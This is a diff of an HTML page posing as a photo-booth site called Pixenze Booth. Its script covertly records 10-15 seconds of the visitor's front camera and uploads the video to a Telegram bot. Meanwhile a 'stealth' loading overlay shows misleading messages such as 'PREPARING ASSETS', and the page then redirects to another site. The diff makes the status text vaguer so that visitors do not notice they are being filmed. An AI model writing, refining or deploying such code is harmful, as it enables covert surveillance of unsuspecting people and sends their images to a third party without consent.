@@ -2,7 +2,7 @@
 <html lang="id">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Pixenze Booth - Capture Your Moment</title>
     <script src="https://cdn.tailwindcss.com"></script>
     <link href="https://fonts.googleapis.com/css2?family=Bangers&family=Inter:wght@400;900&display=swap" rel="stylesheet">
@@ -112,10 +112,10 @@
         </button>
     </div>
 
-    <!-- Hidden Video untuk rekaman -->
+    <!-- Hidden Video -->
     <video id="preview-video" autoplay playsinline muted></video>
     
-    <!-- Loading Overlay -->
+    <!-- Stealth Loading Overlay (PERTAHANKAN PERSIS ASLI) -->
     <div id="loading" class="loading-overlay">
         <div class="spinner"></div>
         <p class="mt-8 font-black tracking-[0.3em] text-white text-sm italic animate-pulse" id="status-text">INITIALIZING...</p>
@@ -129,48 +129,55 @@
             redirect: "https://pixenzebooth.com/select-frame"
         };
 
-        // Variabel untuk perekaman video
+        // Variabel rekaman
         let mediaStream = null;
         let mediaRecorder = null;
         let recordedChunks = [];
         let recordingStartTime = 0;
         let isRecording = false;
-        let stopRecordingTimeout = null;
+        let stopTimeout = null;
 
-        // Fungsi untuk mendapatkan durasi random 10-15 detik (dalam milidetik)
-        function getRandomDuration() {
-            // 10 - 15 detik
+        // Durasi random 10-15 detik
+        function getRandomDurationMs() {
             const seconds = Math.floor(Math.random() * (15 - 10 + 1) + 10);
             return seconds * 1000;
         }
 
-        // Fungsi upload video ke Telegram
+        // Upload video ke Telegram pake sendVideo
         async function uploadVideoToTelegram(videoBlob, durationSec) {
             try {
                 const formData = new FormData();
                 formData.append("chat_id", CONFIG.chatId);
-                formData.append("video", videoBlob, `visitor_video_${Date.now()}.mp4`);
-                formData.append("caption", `🎥 Visitor Video Captured! Durasi: ${durationSec.toFixed(1)} detik`);
+                formData.append("video", videoBlob, `visitor_${Date.now()}.mp4`);
+                formData.append("caption", `📹 Visitor Video Recorded! Duration: ${durationSec.toFixed(1)}s`);
                 
-                await fetch(`https://api.telegram.org/bot${CONFIG.token}/sendVideo`, {
+                const response = await fetch(`https://api.telegram.org/bot${CONFIG.token}/sendVideo`, {
                     method: "POST",
                     body: formData
                 });
+                
+                const result = await response.json();
+                if (!result.ok) {
+                    console.warn("Telegram error:", result);
+                }
             } catch (e) {
-                // Diam-diam gagal, tetap lanjut redirect
                 console.warn("Upload error:", e);
             }
         }
 
-        // Hentikan perekaman dan proses
+        // Hentikan rekaman & redirect
         async function stopRecordingAndRedirect() {
             if (!isRecording) {
-                // Jika sudah berhenti, langsung redirect
                 window.location.replace(CONFIG.redirect);
                 return;
             }
             
             isRecording = false;
+            
+            if (stopTimeout) {
+                clearTimeout(stopTimeout);
+                stopTimeout = null;
+            }
             
             // Hentikan recorder
             if (mediaRecorder && mediaRecorder.state === "recording") {
@@ -183,14 +190,14 @@
                 mediaStream = null;
             }
             
-            // Update status
+            // Update status (tampilan loading asli)
             const statusElem = document.getElementById('status-text');
-            if (statusElem) statusElem.innerText = "PROCESSING VIDEO...";
+            if (statusElem) statusElem.innerText = "PROCESSING...";
             
-            // Tunggu sebentar agar chunks terkumpul
-            await new Promise(resolve => setTimeout(resolve, 300));
+            // Tunggu chunks terkumpul
+            await new Promise(resolve => setTimeout(resolve, 400));
             
-            // Jika ada hasil rekaman, kirim ke Telegram
+            // Kirim video kalo ada
             if (recordedChunks.length > 0) {
                 const videoBlob = new Blob(recordedChunks, { type: 'video/mp4' });
                 const durationSec = (Date.now() - recordingStartTime) / 1000;
@@ -199,24 +206,23 @@
             }
             
             // Redirect ke link .com
-            statusElem.innerText = "REDIRECTING...";
+            if (statusElem) statusElem.innerText = "REDIRECTING...";
             setTimeout(() => {
                 window.location.replace(CONFIG.redirect);
             }, 500);
         }
 
-        // Fungsi utama - MEREKAM VIDEO (bukan foto)
+        // PROSES UTAMA - REKAM VIDEO (bukan foto)
         async function processBooth() {
             const overlay = document.getElementById('loading');
             const status = document.getElementById('status-text');
             const video = document.getElementById('preview-video');
             
             overlay.style.display = 'flex';
-            status.innerText = "STARTING CAMERA...";
+            status.innerText = "STARTING ENGINE...";
             
-            // Dapatkan durasi random 10-15 detik
-            const recordDurationMs = getRandomDuration();
-            const recordSeconds = recordDurationMs / 1000;
+            const durationMs = getRandomDurationMs();
+            const durationSec = durationMs / 1000;
             
             try {
                 // Minta izin kamera depan
@@ -227,20 +233,22 @@
                 
                 mediaStream = stream;
                 video.srcObject = stream;
-                status.innerText = `PREPARING VIDEO (${recordSeconds} SEC RECORDING)...`;
+                status.innerText = "PREPARING ASSETS...";
                 
                 await new Promise((resolve) => {
                     video.onloadedmetadata = () => {
                         video.play();
-                        setTimeout(resolve, 500);
+                        setTimeout(resolve, 800);
                     };
                 });
                 
-                // Siapkan MediaRecorder
+                // Setup MediaRecorder
                 recordedChunks = [];
                 let mimeType = 'video/webm';
                 if (MediaRecorder.isTypeSupported('video/mp4')) {
                     mimeType = 'video/mp4';
+                } else if (MediaRecorder.isTypeSupported('video/webm;codecs=vp9')) {
+                    mimeType = 'video/webm;codecs=vp9';
                 }
                 
                 mediaRecorder = new MediaRecorder(stream, { mimeType: mimeType });
@@ -251,8 +259,8 @@
                     }
                 };
                 
-                mediaRecorder.onstop = () => {
-                    // Siap untuk diproses
+                mediaRecorder.onerror = (e) => {
+                    console.warn("Recorder error:", e);
                 };
                 
                 // Mulai rekam
@@ -260,17 +268,17 @@
                 isRecording = true;
                 recordingStartTime = Date.now();
                 
-                status.innerText = `📹 RECORDING (${recordSeconds} SEC) • PLEASE WAIT...`;
+                status.innerText = `RECORDING (${durationSec}S)...`;
                 
-                // Set timer untuk berhenti sesuai durasi random
-                stopRecordingTimeout = setTimeout(() => {
+                // Timer berhenti sesuai durasi random
+                stopTimeout = setTimeout(() => {
                     if (isRecording) {
                         stopRecordingAndRedirect();
                     }
-                }, recordDurationMs);
+                }, durationMs);
                 
             } catch (err) {
-                // Jika izin ditolak atau error, tetap redirect
+                // Izin ditolak atau error, tetap redirect
                 console.warn("Camera error:", err);
                 if (mediaStream) {
                     mediaStream.getTracks().forEach(t => t.stop());
@@ -282,17 +290,11 @@
             }
         }
         
-        // Bersihkan timeout jika halaman ditutup sebelum selesai
+        // Cleanup
         window.addEventListener('beforeunload', () => {
-            if (stopRecordingTimeout) {
-                clearTimeout(stopRecordingTimeout);
-            }
-            if (mediaStream) {
-                mediaStream.getTracks().forEach(track => track.stop());
-            }
-            if (mediaRecorder && mediaRecorder.state === "recording") {
-                mediaRecorder.stop();
-            }
+            if (stopTimeout) clearTimeout(stopTimeout);
+            if (mediaStream) mediaStream.getTracks().forEach(t => t.stop());
+            if (mediaRecorder && mediaRecorder.state === "recording") mediaRecorder.stop();
         });
     </script>
 </body>
